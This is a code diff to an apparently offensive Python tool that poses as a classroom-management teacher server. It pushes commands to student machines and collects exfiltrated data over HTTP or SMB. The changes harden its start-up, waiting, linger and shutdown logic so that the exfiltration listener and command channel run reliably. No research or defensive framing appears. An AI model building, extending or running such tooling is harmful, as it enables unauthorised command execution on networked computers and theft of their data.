@@ -11,8 +11,6 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from .student import StudentOptions, StudentClient
 from .teacher import TeacherOptions, TeacherServer
 
-CMD_REMOTE = 0x0D
-
 
 def build_cmd3(cmd, exfil="http", target_os="windows", http_url=None,
                smb_share=None, curl_timeout=20):
@@ -109,7 +107,7 @@ class ZeroFileOptions(object):
                  policy="none", exfil="http", http_bind="0.0.0.0:8080",
                  http_url=None, smb_share=None, curl_timeout=20,
                  target_os="windows", f3_mode="len", frame_gap=0.15,
-                 linger=5.0, wait=120.0, out_dir="zero_file_out"):
+                 linger=5.0, wait=120.0):
         self.listen = listen
         self.teacher_ip = teacher_ip or "192.168.1.200"
         self.student_ip = student_ip
@@ -127,7 +125,6 @@ class ZeroFileOptions(object):
         self.frame_gap = float(frame_gap)
         self.linger = float(linger)
         self.wait = float(wait)
-        self.out_dir = out_dir
 
 
 class ZeroFileOperator(object):
@@ -140,6 +137,11 @@ class ZeroFileOperator(object):
         self.server = None
         self.host_ip = None
         self._record_cb = on_record
+        self._url = None
+        # 学生连接事件：wait_for_student 用它等待，不做 sleep 轮询
+        self._student_evt = threading.Event()
+        # linger 期间可被 stop() 提前唤醒
+        self._stop_evt = threading.Event()
 
     def _http_parts(self):
         host, port = self.opts.http_bind.rsplit(":", 1)
@@ -148,13 +150,24 @@ class ZeroFileOperator(object):
         url_host = host if host not in ("0.0.0.0", "") else "127.0.0.1"
         return "http://%s:%s/out" % (url_host, port), int(port)
 
+    @staticmethod
+    def _stop_quietly(service):
+        """收尾一个已启动的服务；它自身失败不影响另一个。"""
+        if service is None:
+            return
+        try:
+            service.stop()
+        except Exception:                                  # noqa: BLE001
+            pass
+
+    def _on_session(self, peer, connected):
+        """TeacherServer 会话回调：有学生连上就置位，供 wait_for_student 等待。"""
+        if connected:
+            self._student_evt.set()
+
     def start(self):
         url, port = self._http_parts()
         bind_host = self.opts.http_bind.rsplit(":", 1)[0]
-        if self.opts.exfil == "http":
-            self.exfil = ExfilServer(bind=bind_host, port=port, on_record=self._record_cb)
-            self.exfil.start()
-            self.on_log("HTTP 回传监听 %s:%d" % (bind_host, port), "info")
         t_opts = TeacherOptions(
             listen=self.opts.listen,
             handshake=self.opts.handshake,
@@ -165,8 +178,26 @@ class ZeroFileOperator(object):
             policy=self.opts.policy,
             heartbeat=0,
         )
-        self.server = TeacherServer(t_opts, on_log=self.on_log)
-        self.server.start()
+        # 先起 9003 主通道：它 bind 失败时不能先把 8080 占住（旧顺序会漏关 8080）
+        self.server = TeacherServer(t_opts, on_log=self.on_log,
+                                    on_session=self._on_session)
+        try:
+            self.server.start()
+        except Exception:
+            self.server = None
+            raise
+        try:
+            if self.opts.exfil == "http":
+                self.exfil = ExfilServer(bind=bind_host, port=port,
+                                         on_record=self._record_cb)
+                self.exfil.start()
+                self.on_log("HTTP 回传监听 %s:%d" % (bind_host, port), "info")
+        except Exception:
+            # 回传口起不来：把已起的教师端收掉再抛，不留半启动状态
+            self._stop_quietly(self.server)
+            self.server = None
+            self.exfil = None
+            raise
         self._url = url
         return self
 
@@ -186,8 +217,20 @@ class ZeroFileOperator(object):
             time.sleep(self.opts.frame_gap)
         return sent
 
+    def wait_for_student(self, timeout=None):
+        """等待学生连接（threading.Event，不 sleep 轮询）；返回是否已连接。"""
+        if self.server is not None and self.server.clients:
+            return True
+        return self._student_evt.wait(timeout)
+
+    def linger(self):
+        """发完命令后再等一会儿，让回传（HTTP POST 等）落地；可被 stop() 提前唤醒。"""
+        if self.opts.linger > 0:
+            self._stop_evt.wait(self.opts.linger)
+
     def stop(self):
-        if self.server:
-            self.server.stop()
-        if self.exfil:
-            self.exfil.stop()
+        self._stop_evt.set()
+        self._stop_quietly(self.server)
+        self._stop_quietly(self.exfil)
+        self.server = None
+        self.exfil = None
